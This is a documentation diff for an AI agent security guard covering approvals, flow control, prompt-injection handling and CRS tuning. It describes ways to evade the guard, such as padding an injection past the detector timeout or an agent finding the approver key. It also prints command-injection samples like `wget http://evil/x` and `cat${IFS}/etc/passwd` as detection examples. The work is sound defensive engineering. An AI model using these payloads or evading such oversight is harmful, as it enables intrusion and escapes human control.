@@ -10,6 +10,116 @@
 
 All three use the same engine (`adapters/inbound/guard` → `core/app`).
 
+### Deciding a held call on the local guard
+
+The proxy port answers the agent and nothing else, so a held call cannot be
+decided there. `--api-listen 127.0.0.1:8788` adds a second listener with the
+approval routes of the Scan API and, with `--store-dir`, its decision search:
+
+```sh
+CIGUA_APPROVER_KEYS="me=$(openssl rand -hex 24)" \
+  cigua guard --local --upstream URL --config DIR \
+  --api-listen 127.0.0.1:8788 --store-dir ~/.cache/cigua/decisions
+```
+
+`cigua approvals list --api http://127.0.0.1:8788` then lists the held calls,
+and `approve` or `deny` decides one (key: `CIGUA_APPROVER_KEY`). The agent
+repeats its request and the approved call passes once. Without the flag, a
+held call on the local guard cannot be approved, so `approve` refuses what
+`strict` refuses. Without `--store-dir` the guard prints only the decisions
+that are not `allow`; the store directory is created for its owner alone.
+
+The agent under the guard runs on the same host, so
+([ADR-0091](adr/0091-approvals-on-the-local-guard.md)):
+
+- the listener scans nothing and takes no tool call, grant or quarantine, and
+  the proxy port serves no approval route;
+- the guard does not start it without an approver key, on an address beyond
+  this host, or with `--upstream` pointing back at it; no flag takes a key;
+- a tool call that names the listener's port is blocked in every flow mode;
+- **the approver key is what stops an agent.** Keep it out of the agent's
+  environment and files: run the agent from another shell, and as another user
+  or in a sandbox when the agent may look for it. With one user this is weaker
+  than a separate reviewer ([known gaps](known-gaps.md#one-user-on-a-developers-machine)).
+
+### Monitor mode, and a call nobody answers
+
+**`flow.mode: monitor` enforces nothing of flow control.** It records on the
+decision which arguments of a call came from untrusted content, and the call
+passes: the planted recipient gets the message. A session that read a flagged
+prompt injection is not held either (the profile's default action applies to
+the content itself). Use it to count what `approve` would ask, then change the
+mode. These still apply under `monitor`, because they are not flow control:
+
+- `deny`, argument constraints, `defaultAction` and `requireApproval`;
+- the detectors, as the `SecurityProfile` sets them;
+- grants, quarantine, and a call that names the guard's approval listener;
+- untrusted content whose flow state cannot be recorded is blocked.
+
+Under `approve`, a call that waits for a person is never released by time or by
+a failure:
+
+| What happens | The call | What the agent is told |
+|---|---|---|
+| Nobody answers | Stays held. The pending approval expires after 1 hour; the next attempt asks again | `pending human approval <id>` |
+| Approved, but not retried within 1 hour | Held again, with a new approval | `pending human approval <id>` |
+| The approval store fails | Refused | `no approval was requested (approval store error)` |
+| The agent already has 100 pending approvals | Refused | `no approval was requested` and the limit |
+| Denied | The same call stays refused for 1 hour | `denied by <approver>` |
+
+### What flow control holds, and what it does not
+
+Flow control (`flow.mode` in an `AgentPolicy`, on every path above) shows which
+untrusted content the arguments of a privileged or egress tool call came from,
+and holds that exact call for review
+([agent security](agent-security.md)). It tracks where argument values came
+from and whether a session read flagged content; it does not infer every way
+content can influence a model. Traffic that bypasses the guard is not
+protected. Earlier work on the same idea: CaMeL, FIDES, FORGE/SASY, Progent,
+MetaGrail and DP-Bits.
+
+- **A call whose arguments take nothing from untrusted content is outside it,
+  by definition.** An injected order that only picks what the agent does, with
+  values the user or the agent already had, is not held for those values. The
+  same holds for an agent that is only impatient: a debug route or a shell
+  command that applies a change without waiting for its approval, for example. Close such routes with the allow list (`allow`,
+  `deny`, argument constraints and `defaultAction: block`), and hold the
+  sanctioned one with `requireApproval`.
+- **Use the `taint` match mode**, which a policy gets when it does not set
+  `flow.match`. `explained` is stricter about values nothing explains, and lets
+  prose through where an argument is marked `explain: exempt`: in the
+  [measured suite](../bench/reports/2026-12-30-flow-release.md) one attack that
+  `taint` holds passes under `explained` that way.
+
+### Before there is an AgentPolicy
+
+With no `AgentPolicy` loaded there is no tool-call control: no call is decided
+and no `tool_call` decision is recorded. Content is still inspected.
+
+**The local guard does not start like that.** It reads `--config` once, so it
+exits with status 2 and one line that names the fix:
+
+```text
+no AgentPolicy in --config, so no tool call would be decided: add an AgentPolicy to the --config DIR, or pass --allow-no-agent-policy to inspect content only
+```
+
+`--allow-no-agent-policy` starts it anyway and prints a warning that tool calls
+are not decided. Use it to protect an application that calls no tools.
+
+**The cluster guard (`cigua-guard`) starts and serves**, because policies
+arrive after it: the operator renders them into the ConfigMap it mounts, which
+it reads again every `-reload-interval`. While no `AgentPolicy` is loaded,
+before the first one arrives and again if the last one is removed:
+
+| Path | A tool call |
+|---|---|
+| Envoy `ext_proc` | Passes, with no decision. `-require-agent-policy` applies only once any `AgentPolicy` is loaded |
+| Scan API `POST /v1/toolcall` | Refused, `no AgentPolicy for <identity>`; not in the decision log |
+
+`/readyz` does not wait for a policy. Apply the `AgentPolicy` objects before
+you send agent traffic, and check `agent_policies` in the guard's
+`cigua-guard ready` and `configuration reloaded` log lines.
+
 ## Protocols
 
 The guard inspects by default ([ADR-0015](adr/0015-inspect-by-default.md)):
@@ -17,6 +127,10 @@ it decodes the JSON document and inspects **every string in it**. The fields
 below decide the direction and role of a string. Any other string (a new
 field, an unknown role, a new block type) is inspected as untrusted content
 in the direction of the message.
+
+Not read as text: a provider's own constants (`"type": "text"`), and in the
+schema of a tool's arguments the seven JSON Schema type names and the
+`required` names of declared arguments. Any other value there is.
 
 | Format | Request | Response |
 |---|---|---|
@@ -187,7 +301,12 @@ Rules that hold for every format:
   written: being valid base64 does not make it a payload. Remote image and
   file URLs are never fetched; such parts are unresolved and follow the
   profile's multimodal policy (flag in prompts and responses, block in tool
-  calls and results).
+  calls and results). HTML that no extractor serves is inspected as raw
+  markup and flagged with `CG-PI-006` in every direction, unless
+  `multimodal.unresolved` is stricter than `flag`, a rule for `CG-PI-006`
+  blocks it in tool calls and results (the strict example profile has one) or
+  the guard cannot read all of it
+  ([HTML without an extractor](multimodal.md#html-without-an-extractor)).
 - **Constants.** In the provider's envelope, a short single-token value
   under `role`, `type`, `model` or an id key is not inspected. Anything with
   a space, or under another key, is. Inside a tool result (below the object
@@ -249,10 +368,28 @@ cannot judge a response against part of the context leaves its grounding
 id out of `checked_ids`, and the failure mode applies. The `ml-detectors`
 NLI check reads only the head that fits beside a response window in 512
 tokens, so the cap never changes what it reads; Bedrock contextual
-grounding takes a source of 50 or 100 text units by Region and fails the
-call past it ([ADR-0015](adr/0015-inspect-by-default.md) amendment,
+grounding takes a source of at most 100,000 characters, above the cap
+([ADR-0015](adr/0015-inspect-by-default.md) amendment,
 2026-12-11). A caller's `grounding_truncated` attribute never reaches a
 detector.
+
+**The question.** A detector call on a response also carries the question
+the response answers, `DetectRequest.query`: the text of the last user
+message of the request, as forwarded to the model, so after any redaction.
+It goes with every window of a buffered or windowed reply, cut to its
+first 8 KiB (`QueryBytes`) on a UTF-8 boundary. Only text parts count, so
+a URL or a file name is not part of it. A user message that holds only
+tool results is passed over for the one before it; one with no text, such
+as an image alone, gives no query rather than an earlier question. It is
+read from chat requests (Chat Completions and the APIs shaped like it,
+Responses, Anthropic, Bedrock Converse, Gemini, Cohere) and the message of
+an A2A request. It is empty on every other direction, for a request with
+no such message (a completion's bare `prompt`, a form, plain text), and on
+the Scan API, which scans one message and has no request to take it from.
+`cloud-guardrails` sends it to Bedrock contextual grounding, whose
+relevance filter judges a reply against it, cut to 1,000 characters.
+Bedrock's handling of it was checked against the plugin's fake only, not
+on a live account.
 
 **Attributes.** A detector call carries each attribute value as at most its
 first 128 KiB (`AttributeBytes`, B522), cut on a UTF-8 boundary: a model or
@@ -300,7 +437,19 @@ plugins:
   ranges or the whole content.
 
 A gap on an id the profile enables, or any skipped content, applies the
-route's failure mode as if the detector had failed. The detections it did
+route's failure mode as if the detector had failed, **unless another detector
+checked it**. So `ml-detectors` beside `cloud-guardrails` keeps a German prompt
+answered that the cloud check does not support. It counts only when:
+
+- the other detector answered in time, skipped nothing, and lists the id as
+  checked. A finding of that id is not enough, whatever its score;
+- for skipped content, others checked every enabled id of the detector that
+  skipped it;
+- the id is not pinned to the detector that left it out, and enough detectors
+  for its `minDetectors` are left.
+
+The verdict's reasons, and so the decision record, still name the detector that
+did not check and those that did. The detections it did
 return still count, and content larger than one window is blocked. The
 verdict's reasons name the detector and the ids or byte ranges. The guard
 reads the normalized copy the same way: a failure or a skipped part there
@@ -323,8 +472,12 @@ It deploys `cigua-ml-detectors` with its own service account and
 X.509-SVID, no egress, and registers it with the guard; a second
 `ml-detectors` in `guard.detectors` fails the render. The image
 (`plugins/ml-detectors/Dockerfile`) holds the four default models, pinned by
-revision and SHA-256, and downloads nothing when it runs. It reports 0.3.0:
-Cigua's own open model, which makes it 0.4.0, is not published.
+revision and SHA-256, and downloads nothing when it runs. The two
+prompt-injection models are third-party ones: Cigua trains and ships none.
+To run another, mount it and name it in `mlDetectors.env`
+([ADR-0079](adr/0079-bring-your-own-detector.md)); an environment that still
+sets `CIGUA_MODEL_PI3`, the removed third model, stops the plugin at start with
+an error that says so.
 
 - **Size.** The image is 7.5 GB. Each pod asks for 2 CPUs and 4 GiB and is
   limited to 6 GiB; one held 1.7 GiB at most over 32 requests sent one after
@@ -345,8 +498,29 @@ Cigua's own open model, which makes it 0.4.0, is not published.
   on your nodes, raise `detectorTimeoutMs`, give the plugin more CPU, or set
   `failureModes.PROMPT: closed`. A 10-core laptop took 0.7 s for the long one,
   but over 1 s for its first prompt after a pause.
-- **False alarms.** The injection classifiers also flag harmless text: one
-  sentence about a shipping report repeated 130 times is blocked. See
+- **Short prompts.** Up to 160 characters the injection models need a higher
+  score than on tool results, because a few words say little and most of them
+  are harmless. A prompt just under the line is a suspicion that
+  [sessions](#session-assessment-multi-turn) add up, not a finding. What that
+  costs is [measured](bench.md#when-the-injection-models-report). To set the
+  line yourself, use `CIGUA_PI_SHORT`, `CIGUA_PI_LONG` and `CIGUA_PI_TOOL` in
+  `mlDetectors.env` ([format](../plugins/README.md)); the plugin then reports a
+  `+byo` build, which Cigua's scorecards do not describe.
+  A detector that runs out of time lets the prompt pass, flagged, under the
+  default profile, so an attacker can pad an injection to get there. While
+  `mlDetectors` is on, the chart therefore raises that profile's
+  `detectorTimeoutMs` from 1,000 to 20,000 (`mlDetectors.detectorTimeoutMs`; a
+  higher value of the profile wins). **A prompt that takes longer still
+  passes**: on 4 CPUs that is somewhere above 8,000 characters. Give the plugin
+  more CPU, or set `failureModes.PROMPT: closed` to refuse it instead. Keep the
+  value under the gateway's ext_proc timeout (30 s in the shipped configs). A
+  body over 64 KiB gets up to ten of these timeouts, so the gateway's timeout
+  ends it first, as an error and never as a pass. Profiles of your own keep the
+  value you give them.
+- **False alarms.** The injection classifiers also flag harmless text: 38% of
+  339 harmless prompts that use the words attacks use, and
+  15% of 124 ordinary messages of 4 to 20 words. What a finding then does
+  [depends on who wrote the text](#prompt-injection-who-wrote-the-text). See
   [known gaps](known-gaps.md) and `cigua coverage` for the measured rates.
 
 `hack/chart-ml-detectors-test.sh` tests the chart. `ML=1
@@ -417,6 +591,93 @@ paranoia 1. A value that is itself a shell command is governed by AgentPolicy
 and the code-safety rule; flagging every backtick span would block markdown
 in message bodies.
 
+**A line break separates commands only in a tool call (coraza-crs 0.8.0).** CRS
+reads a line break as a command separator, and many program names and SQL verbs
+are plain words: `Dear Dana,` and then `Sort out the invoice please` ran `sort`,
+and `Delete a ticket for good` on its own line was SQL. The guard also joins the
+texts of one message with blank lines, so the tool list of an ordinary MCP
+server was refused and no agent could connect. In a prompt, a reply and a tool
+result, eight rules that depend on this (`lineRules` in `detector.go`: 932125,
+932230, 932235, 932250, 932260, 932370, 932380 and 942360) now count only when
+one line matches on its own. Every other rule still reads the text whole. What
+it costs is in the [known gaps](known-gaps.md#pipe-to-shell-in-prompts-and-tool-results).
+
+**A Python program in a tool call is judged by what it does
+([ADR-0089](adr/0089-programs-in-tool-calls-are-read.md),
+[ADR-0093](adr/0093-programs-by-the-effects-they-combine.md)).** A whole file has
+every form the rule set looks for. For an argument that holds a program (`code`,
+`source`, `cell_source`, `snippet` and similar names, the names an AgentPolicy
+adds with `toolClasses[].programArguments`, the content of a `.py` file that is
+written), the guard follows the program without running it:
+
+| What the reader finds | What happens |
+|---|---|
+| harm: deletes the disk or a home directory, a reverse shell, a download or decoded text that is run, credentials read and sent, a start-up file from the network, a fork bomb, a security tool switched off | `CG-AG-006`, score 0.9 |
+| an effect that needs a reason, on something the program itself fixes: a request to a fixed address, a file read or written outside its directory, a command. It counts when the program carries it out, not in a function nobody calls | as for any argument: CRS reads the text |
+| the same on accounts, keys, start-up files, the system's directories, the keyboard or the screen; what a fixed file outside holds, sent away | CRS reads the text, also when nobody calls the function |
+| something it cannot follow (a computed name or path, a program too long) beside something that could be hidden: a sensitive name or a function that runs code, whole, in pieces, backwards or coded | CRS reads the text |
+| code, a command or an address it cannot follow, carried out | CRS reads the text |
+| none of these | CRS and the shell reader get the call without this text; every other detector reads all of it |
+| no Python it can read, another language | CRS reads the text |
+
+What did not count is recorded as `CG-AG-006` with score 0.1, which no profile acts
+on by default. Set `threshold: "0.1"` on that id to stop those programs as well.
+A name the program does not define is taken for a tool of the agent.
+
+A program that does nothing harmful but is badly written passes: the guard does
+not judge code quality. `script` is read as shell, a sibling `language` other
+than Python takes the argument out, and calls over 64 KiB are not read this way.
+What it misses is in the [known gaps](known-gaps.md#programs-in-tool-calls).
+
+**SQL and Python an agent writes are not an attack by their form (coraza-crs
+0.9.0).** CRS is written for form fields, where a statement or a line of code
+has no business: 942350 matches the second statement of any SQL script, 942151
+`ROUND(`, and 932140 (the IF of `cmd.exe`) `if x == 1`. Ten such rules
+(`sqlFormRules` and `codeFormRules` in `ordinary.go`) now count only when they
+still match after what is ordinary has been taken out of the value. The rules
+that `--paranoia 2` and up add are not read this way.
+
+- *SQL.* One complete statement, or a script that creates the tables it uses,
+  with none of what an injection leaves behind: a statement on another table
+  after a condition, `UNION` (since 0.10.0 only when the script did not create
+  every table the statement names), a condition that starts with a constant or
+  compares a thing with itself, a comment that cuts a line off, a value that
+  touches a word, catalog tables, functions that wait, read files or take text
+  apart. Its string literals and comments are matched on their own, as the
+  values they are. In a prompt, a reply and a tool result, sentences may stand
+  around the script; in a tool call's argument they may not. Text the reader
+  cannot cut into statements (`sqlscript.go`) keeps the verdict of the rule
+  set. Ordinary SQL is still reported, with score 0.3.
+- *Code.* `if a == b` where `cmd.exe` could not run a command after it, `> (`
+  with its space, which no shell reads as a substitution, and Python's `ord`
+  and `chr` outside PHP and away from constants.
+
+**A value that ends a command and adds one is an injection (coraza-crs 0.11.0,
+[ADR-0090](adr/0090-command-injection-by-form.md)).** `127.0.0.1; wget
+http://evil/x`, `x$(id)`, `"; cat${IFS}/etc/passwd; "` or `%0Aid` in an argument is
+`CG-CODE-001`, whatever program is named. A small shell reader (`shellform.go`)
+looks for a separator, a line break or a substitution and for something a shell
+runs behind it, in each quoting and under each encoding. It does not read an
+argument that is declared as a command or a program (`command`, `script`, `code`
+and names that end in them) or the text of a file (`content`, `new_string`), and it
+leaves sentences and documents alone, except in an argument that holds one name,
+such as `host` or `path`. A command alone (`id`) breaks out of nothing and is not
+reported, except in an argument that holds a host (`{"ip": "cmd /c ipconfig"}`). A
+prompt or a reply is read only when it is one such line. Since 0.12.0 a value that is
+base64 as a whole and the character references of HTML (`&#59;`) are read decoded.
+
+**A character that changes no structure is data (coraza-crs 0.12.0,
+[ADR-0094](adr/0094-a-character-that-changes-no-structure-is-data.md)).** Several CRS
+rules match one character of a shell or a database wherever it stands: the count of a
+regular expression (`{2,8}`), `${name}` in a template, `$HOME`, a Markdown list that
+begins with "Create". In a tool call they count only where the character can change
+the command line or the statement the value is put into: `;{id,}`, `;${x:-id}` and
+`; drop table t` are findings as before (`structure.go`). A value that is a whole
+program in Python or shell keeps the verdict of the rule set (`program.go`).
+
+The other rules of the set apply as before. What this costs is in the
+[known gaps](known-gaps.md#sql-and-code-written-whole-are-judged-by-what-an-injection-leaves-behind).
+
 **Eight CRS command rules are skipped for tool calls (coraza-crs 0.7.0).** CRS 932230,
 932235, 932250 and 932260 (Unix command execution) match a value that is itself
 a command, which is what the argument of a shell tool call always is, so
@@ -449,14 +710,14 @@ piped to `bash` (recall 0.70 to 0.50, 0.7.0 seed scorecard); through the guard
 
 On the committed lists (`bench/datasets/guard/tool-calls.yaml`), through the
 whole guard: 182 of 182 attack commands blocked (main as of `efb9a5f2`: 91)
-and 23 of 284 ordinary commands (0.6.0: 44; `efb9a5f2`: 77); the bypass and
+and 21 of 284 ordinary commands (0.11.0: 23; 0.6.0: 44; `efb9a5f2`: 77); the bypass and
 residual suites give the same verdict on every sample as with 0.6.0. With
 0.6.0, all 164 attack commands the third audit found allowed were blocked and
 27 of the auditor's 338 ordinary commands (main 64); those two lists were not
-run again. Of the 23, 15 are the command rules of `cigua-code-safety`, by
-design, and 8 are CRS rules that read the arguments of tools that are not a
-shell, which stay for tool calls: 942550 on a JSON text (`echo '{"a":1}' |
-curl -d @- URL`, `kubectl get secret x -o jsonpath='{.data.token}'`), 942100
+run again. Of the 21, 15 are the command rules of `cigua-code-safety`, by
+design, and 6 are CRS rules that read the arguments of tools that are not a
+shell, which stay for tool calls: 942550 on a JSON text with a mark beside it
+(`echo '{"a":1}' | curl -d @- URL`), 942100
 (libinjection) on `find / -name "*xmrig*" -type f` and `docker exec falco
 falco --version`, 934110 on `curl -s http://localhost:8080/health` (it also
 matches the cloud metadata address), and 934100 with 941390 on `node -e
@@ -532,7 +793,19 @@ payload from the detectors (threat T100, [ADR-0012](adr/0012-expansion-security-
   accepts a gRPC message as large as the larger of the request and reply
   limits plus 1 MiB, since Envoy sends a buffered body in one message;
   gRPC's 4 MiB default refused a larger body and Envoy failed closed with
-  500 (B434).
+  500 (B434). A request of exactly 32 MiB passes both shipped gateways
+  (`hack/e2e/gateway-inputs.sh`).
+- A tool call's arguments have no smaller limit of their own: flow control
+  reads them to the end, for destinations and for untrusted values. An
+  argument of 32 MiB took it 2 to 15 seconds of CPU on a developer machine,
+  depending on the text, and up to about 100 bytes of memory for each byte
+  in the worst shapes (T252). When the request ends first, because the
+  client or the gateway's timeout gave up, it stops reading and the call is
+  blocked with the reason "the request ended before this call's arguments
+  were read", in every flow mode: a call read in part never counts as one
+  without destinations. A detector can still take longer than its deadline
+  on tens of MiB of text; that call is blocked (oversized content fails
+  closed), never passed unread.
 - Every `Content-Encoding` line is read. Repeated lines are one list joined
   with commas (RFC 9110 §5.3, 2022-06), as the upstream reads them, so
   `gzip` on one line and `br` on the next is a stacked coding and is
@@ -558,6 +831,7 @@ use only the standard library and never fetch anything (SEC-05, SEC-14):
 | `CG-CODE-003` | `cigua-packages` | the same installs, of a name one edit away from a package on the AI watchlist (`catalog/ai-packages.yaml`; PyPI and npm only), or from an untrusted source: a plaintext or bare-public-IP index or direct URL (an index flag is read with its value, uv's `--index` also as `NAME=URL`, and pip's and pipx's `--index` as the `--index-url` it abbreviates, B418; hosts read by the guard's shared URL reader; when browsers and RFC 3986 parsers read a URL two ways, the worse host counts; an IPv4 address in shorthand, octal or hex, such as `https://3405803783/`, is a bare IP) | score 0.7; set the rule to `flag` in a profile if it is too strict. A watchlisted name from a non-default https index, a VCS URL or a direct archive scores 0.45 (reported) |
 | `CG-CODE-004` | `cigua-packages` | RESPONSE, TOOL_CALL: install of a PyPI or npm name missing from the local registry snapshot (`cigua intel sync --names all`). Skipped: direct URLs, custom indexes, conda, npm scopes, watchlisted names, ecosystems without a snapshot | score 0.45 (reported); a profile can flag or block it |
 | `CG-CODE-001` / `CG-AG-006` | `cigua-code-safety` | RESPONSE and TOOL_RESULT (`CG-CODE-001`), TOOL_CALL (`CG-AG-006`): a download piped or substituted into a shell or interpreter, PowerShell download-and-run or `-enc`, recursive `rm` of `/`, `~`, `$HOME` or a system directory, `mkfs`/`dd`/redirects to a raw disk, fork bombs, reverse shells, `chmod 777 /`, setuid shells, a credential file plus a network tool in one command; in a tool call only, the command classes listed in [bench.md](bench.md#tool-call-command-classes-b643) (a security tool or the firewall switched off, an account or privilege change, a credential file printed, the environment, a secret or a credential directory sent, a downloaded file or a decoded payload run, a miner). JSON tool arguments are decoded, and a string in them that is a JSON document (a tool call's `arguments` string) is decoded again; JSON escaped in other text is read as it decodes too (B566); a quote (typographic too), a clause's punctuation or a redirection against the shell word (`"... \| bash"`, `... \| sh.`, `\|sh>/dev/null`), a filter stage (`\| base64 -d \| sh`, `\| tee log \| sh`), `$SHELL` and `exec sh` do not hide the pipeline (B549). It does not run on prompts (measured in [bench.md](bench.md#pipe-to-shell-installers-b549)) | 0.9 in a reply and a tool call; in a tool result every score is capped at 0.45 (recorded, below the default threshold, so a tool result is never blocked or flagged by default; a profile that lowers the `CG-CODE-001` threshold flags it). In a reply, an https installer from a named host piped to a shell scores 0.45, and so does prose that names the pattern with no source (`curl \| sh`, `curl … \| sh`, `wget -O- URL \| bash`). The patterns match command syntax, so a tutorial quoting a working reverse shell is blocked in a reply; set `CG-CODE-001` to `flag` where that is expected |
+| `CG-PI-003` | `cigua-tool-descriptions` | TOOL_RESULT, tool definitions only (a server's `tools/list`, the `tools` of a request): the wordings `cigua scan` reports critical in a saved list, such as hiding an action from the user or putting a secret in a parameter ([ADR-0087](adr/0087-tool-descriptions-by-rules-in-the-guard.md)) | score 0.9 (fires) |
 | `CG-SPL-001` | `cigua-prompt-leak` | RESPONSE: the reply repeats the request's system prompt verbatim (case and white space ignored). The guard keeps the system text of the request for this; the Scan API takes it as `system` on `/v1/scan/message` | 200+ characters or 60% of the prompt score 0.9; 80+ characters score 0.6; shorter quotes are not reported. A paraphrased or translated leak needs a model |
 
 - The threat-intel cache is filled by `cigua intel sync`
@@ -648,7 +922,8 @@ STREAMED. The local guard streams the same way.
 Trade-off: an attack longer than one window, or one only the whole reply
 shows, can be partly released before it is detected. Keep `buffered` where
 that is not acceptable, for example strict DLP. End-to-end test:
-`hack/e2e/streaming.sh` (real Envoy).
+`hack/e2e/streaming.sh` (real Envoy; Chat Completions, Bedrock
+ConverseStream and Gemini streams).
 
 ## Actions
 
@@ -670,6 +945,9 @@ Anthropic `permission_error`, AWS `AccessDeniedException`, Google
 `PERMISSION_DENIED`, JSON-RPC error `-32001` for MCP/A2A; see [providers](providers.md)). Failure
 mode per direction: tool calls/results closed, chat open (SecurityProfile).
 
+A finding whose action is `flag` takes no part in a redaction that another
+finding causes: its span is not masked, and it needs none.
+
 `POST /v1/scan` with `parts` (the strings of one structured value, such as a
 tool output, with `content` them joined by two newlines) inspects and
 records the joined value once. When it does not pass, each part is inspected
@@ -688,6 +966,96 @@ request's action when it was not `allow`, and a block later in the stream
 ends it with an error event (B396). The header is set on replies only. Until
 2026-12-11 ext_proc set it only on a block or a rewritten body, and a
 rewritten request carried it to the upstream (B466).
+
+## Prompt injection: who wrote the text
+
+A prompt-injection finding does not have to block ([ADR-0088](adr/0088-injection-findings-restrict.md)).
+Two settings of the SecurityProfile decide, by who wrote the text:
+
+```yaml
+spec:
+  injection:
+    userPrompts: trusted         # trusted (default) | untrusted
+    untrustedContent: restrict   # restrict (default) | block
+```
+
+**Set `userPrompts: untrusted` when strangers use the application**, such as a
+public chatbot. There the user is the adversary: jailbreaks, attempts to read the
+system prompt. The default is right only for an assistant whose users you trust,
+and the guard cannot tell which one it protects. The chart and `cigua init` write
+`trusted` into the profile with both values explained, and the chart's install
+notes warn until you choose `untrusted`. The guard warns at start when a profile
+does not say.
+
+| Text | Default | With the stricter setting |
+|---|---|---|
+| The user's own prompt | Flagged, passes | `userPrompts: untrusted`: the profile's action, for everything in the prompt, files included |
+| The model's chat reply | Flagged, passes, so that a reply that quotes such a prompt passes too | the same |
+| Tool result, fetched page, retrieved document, file, media, another agent's message, tool definition | **Restricts the session** | `untrustedContent: block`: the profile's action |
+| Text whose author the request does not name | As a tool result | as a tool result |
+| Tool definition with a known hidden order (`cigua-tool-descriptions`) | Blocks | blocks |
+| System prompt, tool-call arguments, media in a reply | The profile's action | the same |
+
+*Restricts* means: the text passes with action `flag`, and flow control holds
+every later privileged or egress call of the session for approval, or refuses it
+under `flow.mode: strict`, whatever its arguments. The hit is `flagged_session`.
+Read and write calls and the conversation go on. The mark lasts 30 minutes from
+the last flagged content. A call held this way names the finding and the content
+it was in ([why a call was held](console.md#why-a-call-was-held)).
+
+The settings cover the ids of the category `prompt_injection` (without
+`CG-PI-006`) and `CG-AG-001`, and only where the profile's `defaultAction` would
+decide. **A rule that names an action keeps it**: `{id: CG-PI-001, action: block}`
+blocks everywhere, and `action: flag` only records, without a mark. The settings
+never make a profile stricter.
+
+**When a mark would hold nothing, the finding blocks as before**, and the verdict
+says why. A session is restricted only when all of these are true:
+
+- the exchange has a [session id](#session-identity);
+- an AgentPolicy covers the agent, has `toolClasses`, does not only `monitor`,
+  and allows at least one privileged or egress tool;
+- this guard inspects replies (not `-no-response-inspection`).
+
+So a guard with only a SecurityProfile still blocks an injected tool result. The
+guard warns at start and at each reload when no loaded policy can hold a call. If
+the mark cannot be stored, the text is blocked.
+
+### Text the user did not write inside a prompt
+
+Many applications paste retrieved text into the user message, and the guard sees
+one user message. From best to weakest:
+
+1. Send the text as what it is: a `tool` message, or a `document` or
+   `search_result` block inside a tool result. Only that part is untrusted.
+2. With the Scan API or an SDK, scan it by itself with `provenance: untrusted`, or
+   mark a formatted prompt `provenance: unknown`. The LangChain, LlamaIndex and
+   Semantic Kernel hooks of the Python SDK do so for the prompts they get
+   already formatted.
+3. Through a gateway, send `X-Cigua-Prompt-Origin: unknown` (or `untrusted`) with
+   the request, or `prompt_origin` in `/v1/scan/message`. It covers every user
+   message of the request.
+
+These only lower trust, so any client may send them, and a value the guard does
+not know counts as `unknown`. Plain text, a form or a JSON API the guard does not
+know is of unknown origin by itself, outside a `user` role.
+
+### What the default does not stop
+
+A restricted text still reaches the model. It can make the model lie to the user
+or recommend a bad link, and no tool call shows it. Exfiltration links, malicious
+packages and a leaked system prompt in the reply keep their own checks. Where a
+person acts on the answer alone, set `untrustedContent: block`. A tool classed
+`read` is never held: class one that fetches any URL `egress`. More in
+[known gaps](known-gaps.md#an-injection-finding-does-not-stop-harm-without-a-tool-call).
+
+### The behaviour before this change
+
+```yaml
+injection: {userPrompts: untrusted, untrustedContent: block}
+```
+
+The `strict` profile of `cigua init` sets both.
 
 ## Limits and metrics
 
@@ -815,6 +1183,11 @@ rewritten request carried it to the upstream (B466).
   nothing; B227). The owner's AgentPolicy may list identities that use
   its ids as delegates, `spec.a2a.delegates`; their exchanges are recorded
   as `a2a_delegated` decisions (B227, [ADR-0048 amendment 3](adr/0048-a2a-ids-bound-to-identity.md#amendment-3-2026-12-11-declared-delegation-built-b227)).
+  `spec.a2a.delegateTTL` (`8h`; 1m to 720h) ends a delegate's use of an id
+  that long after it was first bound to its owner, whoever used it since, and
+  `spec.a2a.requireActorClaim: true` refuses a delegate whose signed session
+  claim does not name the owner in its actor chain
+  ([ADR-0048 amendment 5](adr/0048-a2a-ids-bound-to-identity.md#amendment-5-2026-12-28-limits-on-a-delegate-and-a-view-of-its-use-b535)).
   `-a2a-bind` (default on), `-a2a-max-bindings` (default
   100,000 live bindings; a full store blocks an exchange that names a new
   id, no live binding is evicted) and `-a2a-binding-ttl` (default 24h
@@ -881,7 +1254,7 @@ rewritten request carried it to the upstream (B466).
 
 ## Shadow detectors
 
-A candidate detector, such as a retrained model, can see real traffic
+A candidate detector, such as one with another model, can see real traffic
 without deciding anything ([ADR-0035](adr/0035-detector-lifecycle.md)):
 
 ```yaml
@@ -1150,6 +1523,7 @@ header name, URL or key id:
 | `state`, `flow_store` | `memory` or `kubernetes`; `memory` or `jetstream` |
 | `default_profile` | the profile routes that name none run (`-profile`, else `default`) |
 | `reasoning_bind`, `a2a_bind`, `require_agent_policy`, `response_inspection`, `broker_enabled` | as the flags set them |
+| `approval_decided_by` | `true`: a decision on an approval records `decided_by`, the person the approver key names; a guard without the field ignores it |
 
 `cigua coverage --scan-api URL` rates the profile the guard reports in
 `default_profile` (key: `CIGUA_QUERY_KEY`, else `CIGUA_APPROVER_KEY`;
@@ -1218,6 +1592,60 @@ more than one SPIFFE URI, a header sent twice, or a malformed value gives no
 identity. Only the text format (Envoy's default) is read: the JSON format
 (Envoy 1.38.0, changelog, 2026-04-23) gives no identity. `FuzzXFCC` runs in
 `make fuzz`.
+
+#### The connection as a session
+
+With `-session-from-connection`, ext_proc traffic gets one session per
+downstream connection of the gateway ([ADR-0044 amendment
+4](adr/0044-session-identity.md#amendment-4-2026-12-29-the-envoy-instance-is-the-ext_proc-peer)).
+The id is `conn:` and a SHA-256 over the address of the Envoy that sends
+the ext_proc stream and Envoy's `connection.id`, `source.address` and
+`source.port`; decisions record `session_source: connection`. Every guard
+replica derives the same id. It needs:
+
+- an authenticated gateway (`-gateway-id`, or local mode): attributes of
+  another peer give no session;
+- the three attributes. Standalone Envoy:
+  `request_attributes: [xds.route_name, xds.cluster_name, xds.virtual_host_name, connection.id, source.address, source.port]`.
+  Envoy Gateway, in the EnvoyExtensionPolicy:
+  `request: {body: Buffered, attributes: [xds.route_name, connection.id, source.address, source.port]}`.
+
+With one of them missing there is no connection session, and the request is
+resolved as without the flag. A claim and the `-session-header` come before
+the connection. An AgentPolicy with `sessionKeys` never takes it: a request
+without its claim stays `unsigned`.
+
+**Use it only where the agent does not control its connections** (a
+framework or a sidecar holds them). An agent that opens a new connection
+starts a new session. A client that opens a connection per call, as many
+MCP and HTTP clients do, gets a new session each time: once the agent has
+read untrusted content, a privileged call on a new connection is held as
+`unknown_session` (seen on 2026-12-29 with Envoy 1.40.2: a second
+`tools/call` on a connection of its own was held for approval after an
+earlier one had read the server's reply). Untrusted content read on the old
+connection holds the new
+session only until the new session has traffic of its own, such as a
+scanned prompt; after that only the values in that session's own history
+are tracked. Signed session claims do not have this limit. It also has
+these:
+
+- Without the flag, an agent with no session keeps one flow state for all
+  its traffic; with it, the state is split by connection. A connection pool
+  or an HTTP/2 connection that several tasks share merges them; one task
+  over several connections splits.
